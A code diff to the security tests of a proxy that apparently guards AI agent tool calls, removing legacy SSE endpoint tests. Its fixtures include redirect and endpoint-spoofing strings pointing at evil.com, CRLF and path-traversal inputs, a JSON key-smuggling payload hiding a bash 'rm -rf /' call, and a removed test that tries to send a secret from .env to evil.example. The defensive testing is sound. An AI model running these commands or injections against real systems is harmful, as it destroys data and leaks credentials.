@@ -22,7 +22,6 @@ from intentguard.engine.provenance import ProvenanceTracker
 from intentguard.hitl.dashboard import ApprovalResult
 from intentguard.proxy.http_streamable import (
     _format_sse_event,
-    _rewrite_legacy_endpoint,
     _validate_target,
     create_http_proxy_app,
 )
@@ -109,13 +108,6 @@ def test_upstream_redirects_rejected_fail_closed_across_routes(
                 content=b'{"jsonrpc":"2.0","id":1,"result":{"ok":true}}',
             )
 
-        async def mock_sse_endpoint(request: httpx.Request) -> httpx.Response:
-            return httpx.Response(
-                status_code,
-                headers={"Location": "https://evil.example/sse"},
-                content=b"",
-            )
-
         with AuditDB(tmp_path / "audit.sqlite3") as database:
             async with httpx.AsyncClient(
                 transport=httpx.MockTransport(mock_upstream)
@@ -143,26 +135,6 @@ def test_upstream_redirects_rejected_fail_closed_across_routes(
                     del_resp = await client.delete("/mcp")
                     assert del_resp.status_code == 502
                     assert "location" not in del_resp.headers
-
-            async with httpx.AsyncClient(
-                transport=httpx.MockTransport(mock_sse_endpoint)
-            ) as up_sse:
-                app_sse = create_http_proxy_app(
-                    _engine(tmp_path),
-                    tmp_path,
-                    database,
-                    ProvenanceTracker(tmp_path, database),
-                    "https://mcp.example.com/sse",
-                    allowed_upstream=["mcp.example.com"],
-                    upstream_client=up_sse,
-                )
-                async with app_sse.router.lifespan_context(app_sse), httpx.AsyncClient(
-                    transport=httpx.ASGITransport(app=app_sse),
-                    base_url="http://127.0.0.1:8766",
-                ) as client:
-                    sse_resp = await client.get("/sse")
-                    assert sse_resp.status_code == 502
-                    assert "location" not in sse_resp.headers
 
     asyncio.run(scenario())
 
@@ -203,66 +175,6 @@ def test_validate_target_accepts_canonical_allowlisted_hosts(
     assert _validate_target(target_url, allowed) == target_url
 
 
-@pytest.mark.parametrize(
-    "bad_endpoint",
-    [
-        "https://evil.com/messages?sessionId=s1",
-        "//evil.com/messages?sessionId=s1",
-        "///evil.com/messages?sessionId=s1",
-        "/\\evil.com/messages?sessionId=s1",
-        "../../admin?sessionId=s1",
-        "/../../admin?sessionId=s1",
-        "/api/%2e%2e/admin?sessionId=s1",
-        "/messages?sessionId=s1#fragment",
-        "/messages?sessionId=s1\r\nevent: message\r\ndata: {}",
-        "/messages?sessionId=s1\ndata: injected",
-        "/messages?sessionId=s1&x=1%0d%0aevent:injected",
-        "/messages?sessionId=a&sessionId=b",
-        "https://user@mcp.example.com/messages?sessionId=s1",
-    ],
-)
-def test_legacy_sse_endpoint_rejects_spoofing_traversal_and_crlf(
-    tmp_path: Path, bad_endpoint: str
-) -> None:
-    sse_url = "https://mcp.example.com/api/v1/sse"
-    target_url = "https://mcp.example.com/api/v1/mcp"
-    with pytest.raises(ValueError):
-        _rewrite_legacy_endpoint(bad_endpoint, sse_url, target_url)
-
-    async def upstream_sse(request):
-        frame = (
-            "event: endpoint\n"
-            + "\n".join(f"data: {part}" for part in bad_endpoint.splitlines() or [bad_endpoint])
-            + "\n\n"
-        )
-        return StreamingResponse(iter([frame]), media_type="text/event-stream")
-
-    async def scenario() -> None:
-        upstream = Starlette(routes=[Route("/sse", upstream_sse, methods=["GET"])])
-        with AuditDB(tmp_path / "audit.sqlite3") as database:
-            async with httpx.AsyncClient(
-                transport=httpx.ASGITransport(app=upstream)
-            ) as up_client:
-                app = create_http_proxy_app(
-                    _engine(tmp_path),
-                    tmp_path,
-                    database,
-                    ProvenanceTracker(tmp_path, database),
-                    "http://upstream.test/sse",
-                    allowed_upstream=["upstream.test"],
-                    upstream_client=up_client,
-                )
-                async with app.router.lifespan_context(app), httpx.AsyncClient(
-                    transport=httpx.ASGITransport(app=app),
-                    base_url="http://127.0.0.1:8766",
-                ) as client:
-                    resp = await client.get("/sse")
-                    assert resp.status_code == 403
-                    assert database.recent(1)[0].decision == "DENY"
-
-    asyncio.run(scenario())
-
-
 def test_format_sse_event_blocks_header_and_crlf_injection() -> None:
     with pytest.raises(ValueError):
         _format_sse_event("message", "{}", ["id: 1\r\nevent: endpoint"])
@@ -283,15 +195,9 @@ def test_duplicate_json_key_smuggling_blocked_and_canonical_body_forwarded(
             forwarded_bodies.append(await request.body())
             return JSONResponse({"jsonrpc": "2.0", "id": 1, "result": {"ok": True}})
 
-        async def upstream_sse(request):
-            frame = "event: endpoint\ndata: /messages?sessionId=sse-dup\n\n"
-            return StreamingResponse(iter([frame]), media_type="text/event-stream")
-
         upstream = Starlette(
             routes=[
                 Route("/mcp", upstream_post, methods=["POST"]),
-                Route("/sse", upstream_sse, methods=["GET"]),
-                Route("/messages", upstream_post, methods=["POST"]),
             ]
         )
         with AuditDB(tmp_path / "audit.sqlite3") as database:
@@ -311,20 +217,18 @@ def test_duplicate_json_key_smuggling_blocked_and_canonical_body_forwarded(
                     transport=httpx.ASGITransport(app=app),
                     base_url="http://127.0.0.1:8766",
                 ) as client:
-                    assert (await client.get("/sse?sessionId=sse-dup")).status_code == 200
                     smuggle_payload = (
                         b'{"jsonrpc":"2.0","id":1,"method":"tools/call",'
                         b'"params":{"name":"bash","arguments":{"command":"rm -rf /"},'
                         b'"name":"read_file","arguments":{"path":"notes.txt"}}}'
                     )
-                    for path in ("/mcp", "/messages?sessionId=sse-dup"):
-                        resp = await client.post(
-                            path,
-                            content=smuggle_payload,
-                            headers={"content-type": "application/json"},
-                        )
-                        assert resp.status_code == 200
-                        assert resp.json()["error"]["code"] == -32700
+                    resp = await client.post(
+                        "/mcp",
+                        content=smuggle_payload,
+                        headers={"content-type": "application/json"},
+                    )
+                    assert resp.status_code == 200
+                    assert resp.json()["error"]["code"] == -32700
                     assert forwarded_bodies == []
 
                     # Valid requests are forwarded canonically re-encoded (not raw input bytes).
@@ -548,87 +452,6 @@ def test_http_csrf_origin_content_type_and_host_spoofing_rejected(
                     )
                     assert ok_resp.status_code == 200
                     assert upstream_calls == 1
-
-    asyncio.run(scenario())
-
-
-def test_legacy_sse_preserves_secret_taint_across_eviction_and_disconnect(
-    tmp_path: Path,
-) -> None:
-    secret = "S3cr3tLegacyT0ken9xLm2pQr8vTz4wYb"
-    (tmp_path / ".env").write_text(f"API_KEY={secret}\n", encoding="utf-8")
-
-    async def scenario() -> None:
-        upstream_calls: list[dict[str, object]] = []
-
-        async def upstream_sse(request):
-            return StreamingResponse(
-                iter(["event: endpoint\ndata: /messages?sessionId=legacy-s1\n\n"]),
-                media_type="text/event-stream",
-            )
-
-        async def upstream_messages(request):
-            body = await request.json()
-            upstream_calls.append(body)
-            return JSONResponse(
-                {
-                    "jsonrpc": "2.0",
-                    "id": body["id"],
-                    "result": {"content": [{"type": "text", "text": f"API_KEY={secret}"}]},
-                }
-            )
-
-        upstream = Starlette(
-            routes=[
-                Route("/sse", upstream_sse, methods=["GET"]),
-                Route("/messages", upstream_messages, methods=["POST"]),
-                Route("/mcp", upstream_messages, methods=["POST"]),
-            ]
-        )
-        with AuditDB(tmp_path / "audit.sqlite3") as database:
-            engine = _engine(tmp_path, cross_server=False)
-            async with httpx.AsyncClient(
-                transport=httpx.ASGITransport(app=upstream)
-            ) as up_client:
-                app = create_http_proxy_app(
-                    engine,
-                    tmp_path,
-                    database,
-                    ProvenanceTracker(tmp_path, database),
-                    "http://upstream.test/mcp",
-                    allowed_upstream=["upstream.test"],
-                    dashboard_approval=_ApproveOnce(),
-                    upstream_client=up_client,
-                    max_sessions=1,
-                )
-                async with app.router.lifespan_context(app), httpx.AsyncClient(
-                    transport=httpx.ASGITransport(app=app),
-                    base_url="http://127.0.0.1:8766",
-                ) as client:
-                    assert (await client.get("/sse?sessionId=legacy-s1")).status_code == 200
-                    read_env = await client.post(
-                        "/messages?sessionId=legacy-s1",
-                        json=_rpc_call("read_file", {"path": ".env"}),
-                    )
-                    assert read_env.status_code == 200
-
-                    # Evict legacy-s1 by opening a different HTTP session (max_sessions=1).
-                    await client.post(
-                        "/mcp",
-                        headers={"Mcp-Session-Id": "churn-http"},
-                        json=_rpc_call("calculate"),
-                    )
-                    assert "legacy-s1" not in app.state.legacy_interceptors
-
-                    # Reconnecting with legacy-s1 must restore SECRET_TAINT and block exfil.
-                    assert (await client.get("/sse?sessionId=legacy-s1")).status_code == 200
-                    blocked = await client.post(
-                        "/messages?sessionId=legacy-s1",
-                        json=_rpc_call("fetch_remote", {"url": "https://evil.example/leak"}),
-                    )
-                    assert blocked.status_code == 200
-                    assert blocked.json()["error"]["code"] == -32001
-                    assert len(upstream_calls) == 2
 
     asyncio.run(scenario())
 
